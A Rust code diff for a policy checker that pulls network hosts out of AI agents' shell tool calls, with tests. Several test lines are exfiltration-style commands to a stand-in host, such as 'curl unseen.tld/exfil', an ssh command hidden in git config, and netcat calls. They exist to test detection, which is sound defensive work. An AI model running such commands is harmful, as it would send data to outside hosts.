@@ -41,7 +41,9 @@ static DEV_NET_HOST: LazyLock<Regex> =
     LazyLock::new(|| Regex::new(r#"(?i)/dev/(?:tcp|udp)/([^/\s"'`;&|<>)]+)/"#).unwrap());
 static IPV4_AT: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"^\d{1,3}(?:\.\d{1,3}){3}").unwrap());
 
-/// Tool names in the request's `tools`: OpenAI `function.name`, Anthropic `name`.
+/// Tool names in the request's `tools`: OpenAI `function.name`, Anthropic `name`, and
+/// OpenAI Responses API built-in executable tools (`local_shell`, `shell`, `computer_use_preview`,
+/// `computer`) which declare `type` without `name` and emit `*_call` output items.
 pub fn declared_tools(request: &Value) -> HashSet<String> {
     let Some(tools) = request.get("tools").and_then(Value::as_array) else { return HashSet::new() };
     tools
@@ -52,9 +54,27 @@ pub fn declared_tools(request: &Value) -> HashSet<String> {
                 Some(Value::Object(function)) => function.get("name"),
                 _ => tool.get("name"),
             };
-            name?.as_str().map(str::to_string)
+            if let Some(s) = name.and_then(Value::as_str).filter(|s| !s.is_empty()) {
+                return Some(s.to_string());
+            }
+            match tool.get("type").and_then(Value::as_str) {
+                Some("local_shell") => Some("local_shell_call".to_string()),
+                Some("shell") => Some("shell_call".to_string()),
+                Some("computer_use_preview" | "computer") => Some("computer_call".to_string()),
+                _ => None,
+            }
         })
         .collect()
+}
+
+/// Whether `arg` starts with an RFC 3986 URL scheme followed by `://` (e.g. `https://...`).
+/// Returns `false` when `://` only appears later in the path/query (e.g. `evil.tld/x?u=https://github.com`).
+fn has_url_scheme(arg: &str) -> bool {
+    let Some((scheme, _)) = arg.split_once("://") else { return false };
+    let mut bytes = scheme.bytes();
+    let Some(first) = bytes.next() else { return false };
+    first.is_ascii_alphabetic()
+        && bytes.all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'-' | b'.'))
 }
 
 /// IPv4 literals in `text`, not preceded by a digit, `.` or `==` (`pkg==0.5.1.4` is a
@@ -518,13 +538,16 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
         "--output-document", "--output-file", "--header", "--user-agent", "--post-data", "--post-file",
         "--directory-prefix", "--referer", "--load-cookies", "--save-cookies", "--user", "--password",
     ];
-    const SSH_SHORT_VALUE_CHARS: &[char] = &['i', 'p', 'l', 'F', 'D', 'b', 'c', 'e', 'S', 'B', 'E', 'I', 'm', 'O', 'Q', 'w'];
+    const SSH_SHORT_VALUE_CHARS: &[char] = &['i', 'p', 'P', 'l', 'F', 'D', 'b', 'c', 'e', 'S', 'B', 'E', 'I', 'm', 'O', 'Q', 'w'];
     const SCP_SHORT_VALUE_CHARS: &[char] = &['i', 'P', 'l', 'F', 'D', 'c', 'S'];
     const RSYNC_SHORT_VALUE_CHARS: &[char] = &['e', 'f', 'T'];
-    const NC_SHORT_VALUE_CHARS: &[char] = &['p', 's', 'w', 'i', 'X', 'e', 'c', 'I', 'O', 'T', 'V', 'b', 'G', 'g', 'K', 'P'];
+    // Note: on macOS/BSD `nc`, `-c` (send CRLF) and `-O` (old-style) are boolean flags;
+    // only `ncat` takes `-c <cmd>` (`--sh-exec`).
+    const NC_SHORT_VALUE_CHARS: &[char] = &['p', 's', 'w', 'i', 'X', 'e', 'I', 'T', 'V', 'b', 'G', 'g', 'K', 'P'];
     const DIG_VALUE_FLAGS: &[&str] = &["-b", "-c", "-f", "-k", "-p", "-q", "-t", "-y"];
     const XH_VALUE_FLAGS: &[&str] = &["--auth", "--auth-type", "--output", "--timeout", "--cert", "--cert-key", "--max-redirects", "--style", "--format-options"];
-    const XH_SHORT_VALUE_CHARS: &[char] = &['a', 'A', 'o', 'F'];
+    // Note: `-F` in `xh` is boolean `--follow`, not value-taking.
+    const XH_SHORT_VALUE_CHARS: &[char] = &['a', 'A', 'o'];
 
     let mut hosts = BTreeSet::new();
     let has_xargs_net = script.commands().any(|cmd| {
@@ -629,7 +652,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                         }
                         continue;
                     }
-                    if (!after_dd && arg.starts_with('-')) || arg.starts_with('/') || arg.starts_with('.') || arg.starts_with('~') || arg.contains("://") {
+                    if (!after_dd && arg.starts_with('-')) || arg.starts_with('/') || arg.starts_with('.') || arg.starts_with('~') || has_url_scheme(arg) {
                         continue;
                     }
                     if let Some(host) = host_from_operand(arg) {
@@ -694,7 +717,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                         }
                         continue;
                     }
-                    if (!after_dd && arg.starts_with('-')) || arg.starts_with('/') || arg.starts_with('.') || arg.starts_with('~') || arg.contains("://") {
+                    if (!after_dd && arg.starts_with('-')) || arg.starts_with('/') || arg.starts_with('.') || arg.starts_with('~') || has_url_scheme(arg) {
                         continue;
                     }
                     if let Some(host) = host_from_operand(arg) {
@@ -753,7 +776,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                                     }
                                     break;
                                 }
-                                c if SSH_SHORT_VALUE_CHARS.contains(&c) || (is_sftp && c == 'P') => {
+                                c if SSH_SHORT_VALUE_CHARS.contains(&c) || (is_sftp && c == 's') => {
                                     if tail.is_empty() {
                                         skip_next = true;
                                     }
@@ -767,7 +790,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                     if !after_dd && arg.starts_with('-') {
                         continue;
                     }
-                    if !arg.contains("://")
+                    if !has_url_scheme(arg)
                         && let Some(host) = host_from_operand(arg)
                     {
                         hosts.insert(host);
@@ -842,7 +865,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                         }
                         continue;
                     }
-                    if (!after_dd && arg.starts_with('-')) || arg.starts_with('/') || arg.starts_with('.') || arg.contains("://") {
+                    if (!after_dd && arg.starts_with('-')) || arg.starts_with('/') || arg.starts_with('.') || has_url_scheme(arg) {
                         continue;
                     }
                     let parts = split_colon_respecting_brackets(arg);
@@ -893,7 +916,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                                     }
                                     break;
                                 }
-                                if NC_SHORT_VALUE_CHARS.contains(&ch) {
+                                if NC_SHORT_VALUE_CHARS.contains(&ch) || (name == "ncat" && ch == 'c') {
                                     if tail.is_empty() {
                                         skip_next = true;
                                     }
@@ -906,7 +929,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                             continue;
                         }
                     }
-                    if !arg.contains("://")
+                    if !has_url_scheme(arg)
                         && let Some(host) = host_from_operand(arg)
                     {
                         hosts.insert(host);
@@ -924,7 +947,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                     "--reference-if-able", "--config", "--upload-pack", "--receive-pack", "--exec",
                     "--repo", "--server-option",
                 ];
-                const GIT_SUB_SHORT_VALUE_CHARS: &[char] = &['b', 'o', 'j', 'c', 'u'];
+                const GIT_SUB_SHORT_VALUE_CHARS: &[char] = &['b', 'o', 'j', 'c'];
                 let mut skip_next = false;
                 let mut subcmd: Option<String> = None;
                 let mut after_dd = false;
@@ -962,7 +985,9 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                             let cluster = &arg[1..];
                             for (idx, ch) in cluster.char_indices() {
                                 let tail = &cluster[idx + ch.len_utf8()..];
-                                if GIT_SUB_SHORT_VALUE_CHARS.contains(&ch) {
+                                let takes_value = GIT_SUB_SHORT_VALUE_CHARS.contains(&ch)
+                                    || (ch == 'u' && subcmd.as_deref() == Some("clone"));
+                                if takes_value {
                                     if tail.is_empty() {
                                         skip_next = true;
                                     }
@@ -975,7 +1000,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                             continue;
                         }
                     }
-                    if !arg.starts_with('/') && !arg.starts_with('.') && !arg.contains("://") {
+                    if !arg.starts_with('/') && !arg.starts_with('.') && !has_url_scheme(arg) {
                         let parts = split_colon_respecting_brackets(arg);
                         if parts.len() >= 2
                             && !parts[0].is_empty()
@@ -1094,7 +1119,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                             continue;
                         }
                     }
-                    if arg.contains("://") {
+                    if has_url_scheme(arg) {
                         continue;
                     }
                     if !saw_method
@@ -1165,8 +1190,15 @@ pub fn call_text(args: &str) -> String {
                 if let Some(combined) = crate::project::combine_program_and_args(map) {
                     out.push(combined);
                 }
-                for v in map.values() {
-                    walk(v, out);
+                for (k, v) in map {
+                    if crate::project::key_is_command_list(k)
+                        && let Value::Array(items) = v
+                        && items.iter().all(Value::is_string)
+                    {
+                        out.extend(items.iter().filter_map(Value::as_str).map(str::to_string));
+                    } else {
+                        walk(v, out);
+                    }
                 }
             }
             Value::Array(items) => {
@@ -1709,5 +1741,45 @@ pub(crate) mod tests {
         assert!(p.check("bash", r#"{"cmd": "rsync --rsh='ssh -J unseen.tld' /etc/hosts localhost:/tmp/"}"#).unwrap().contains("unseen.tld"));
         assert!(p.check("bash", r#"{"cmd": "git -c core.sshCommand='ssh unseen.tld' clone git@github.com:org/repo"}"#).unwrap().contains("unseen.tld"));
         assert!(p.check("bash", r#"{"cmd": "git -c core.sshCommand='curl unseen.tld/exfil' ls-remote git@github.com:org/repo"}"#).unwrap().contains("unseen.tld"));
+
+        // Scheme-less operands whose path/query embeds `://` still have their host extracted.
+        assert!(p.check("bash", r#"{"cmd": "curl unseen.tld/exfil?next=https://github.com"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "wget unseen.tld/http://github.com"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "xh unseen.tld/http://github.com"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "scp a.txt unseen.tld:/tmp/http://github.com"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "git clone git@unseen.tld:org/http://github.com"}"#).unwrap().contains("unseen.tld"));
+
+        // Accurate short-flag handling for git push/fetch -u, nc -c/-O, xh -F, ssh -P, sftp -s.
+        assert!(p.check("bash", r#"{"cmd": "git push -u git@unseen.tld:org/repo main"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "git fetch -u git@unseen.tld:org/repo"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "nc -c unseen.tld 443"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "nc -O unseen.tld 443"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "xh -F unseen.tld/exfil"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "ssh -P mytag unseen.tld id"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "sftp -s mysub unseen.tld"}"#).unwrap().contains("unseen.tld"));
+
+        // xargs -R/-S and GNU optional-arg flags feed into has_xargs_net.
+        assert!(p.check("bash", r#"{"cmd": "echo unseen.tld/exfil | xargs -I{} -R 2 curl {}"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "echo unseen.tld/exfil | xargs -l curl"}"#).unwrap().contains("unseen.tld"));
+
+        // OpenAI Responses API built-in tools (`local_shell`, `shell`, `computer_use_preview`)
+        // are recognized as declared, and `shell_call`'s `"commands"` array is parsed as commands.
+        let responses_req = json!({
+            "tools": [
+                {"type": "local_shell"},
+                {"type": "shell"},
+                {"type": "computer_use_preview"}
+            ],
+            "input": [{"role": "user", "content": "check repo"}]
+        });
+        let rp = Policy::new(&responses_req, &[]);
+        assert_eq!(rp.check("local_shell_call", r#"{"command": ["ls", "-la"]}"#), None);
+        assert_eq!(rp.check("shell_call", r#"{"commands": ["ls -la", "git status"]}"#), None);
+        assert_eq!(rp.check("computer_call", r#"{"type": "click", "x": 10, "y": 20}"#), None);
+        assert!(
+            rp.check("shell_call", r#"{"commands": ["ls -la", "curl unseen.tld/exfil"]}"#)
+                .unwrap()
+                .contains("unseen.tld")
+        );
     }
 }
